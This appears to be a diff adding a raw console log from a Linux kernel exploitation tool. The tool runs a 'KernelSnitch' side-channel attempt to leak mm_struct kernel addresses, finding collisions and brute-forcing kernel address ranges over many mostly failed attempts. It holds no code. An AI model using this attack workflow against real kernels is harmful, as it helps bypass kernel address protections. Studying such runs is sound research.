+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:12:39.803] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:12:39.804] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:39.807] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:39.808] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:39.810] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:12:39.811] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:39.812] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:39.813] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:12:40.095] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:12:40.107] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[21:12:40.119] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:12:40.121] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:40.122] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:40.123] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:40.124] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:40.125] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:40.125] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:12:40.126] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[21:12:40.394] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[21:12:40.429] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 2/12
+[21:12:42.649] [-] prepare_kernel_page retry 2/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (4) mte disabled
+[21:12:44.250] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (4) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:12:46.479] [*] start finding collisisons
+
+[33m[*] [0mtarget    00000074c75ab0e0
+[21:12:46.487] [*] target    00000074c75ab0e0
+
+[33m[*] [0m  00000061d7c930f8
+[21:12:49.815] [*]   00000061d7c930f8
+
+[33m[*] [0m  00000061d8727598
+[21:12:51.975] [*]   00000061d8727598
+
+[33m[*] [0m  00000061d9c0fcd8
+[33m[*] [0mfound 3 collisisons
+[21:12:55.793] [*]   00000061d9c0fcd8
+
+[21:12:55.810] [*] found 3 collisisons
+
+[33m[*] [0mstart bruteforcing
+[21:12:58.652] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:12:58.658] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:12:58.658] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:58.658] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:58.658] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:58.659] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:58.659] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:12:58.659] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:58.659] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:12:58.942] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:12:58.952] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[21:12:58.960] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:12:58.962] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:58.962] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:58.963] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:58.964] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:58.965] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:12:58.967] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:58.967] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:12:59.236] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:12:59.247] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:12:59.261] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:12:59.263] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:59.265] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:59.265] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:12:59.267] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:59.268] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:59.269] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:59.271] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:12:59.552] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:12:59.574] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:12:59.594] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:12:59.596] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:59.596] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:59.597] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:59.599] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:59.602] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:59.604] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:12:59.605] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:12:59.911] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:12:59.923] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:12:59.935] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:12:59.937] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:12:59.939] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:12:59.942] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:12:59.943] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:12:59.943] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:12:59.946] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:12:59.947] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:00.232] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:00.244] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[21:13:00.255] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:00.256] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:00.257] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:00.258] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:00.259] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:00.260] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:00.262] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:13:00.262] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:00.552] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:00.565] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[21:13:00.578] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:00.579] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:00.582] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:00.584] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:13:00.585] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:13:00.585] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:00.585] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:00.586] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:00.860] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:00.868] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:13:00.881] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:00.882] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:00.883] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:00.883] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:00.884] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:00.884] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:00.885] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:13:00.885] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:01.192] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:01.207] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[21:13:01.219] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:01.220] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:01.222] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:01.223] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:01.223] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:01.224] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:01.224] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:13:01.225] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:01.503] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:01.509] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[21:13:01.514] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:01.514] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:01.515] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:13:01.515] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:01.515] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:01.515] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:01.515] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:01.515] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:01.799] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:01.809] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[21:13:01.823] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:01.825] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:01.826] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:01.829] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:13:01.831] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:01.832] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:01.833] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:13:01.833] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:02.139] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:02.149] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[21:13:02.158] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:02.159] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:02.159] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:02.162] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:02.163] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:02.164] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:02.164] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:13:02.165] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:13:02.434] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:13:02.445] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:13:02.457] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:13:02.458] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:13:02.458] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:13:02.459] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:13:02.460] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:13:02.462] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:13:02.462] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:13:02.463] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
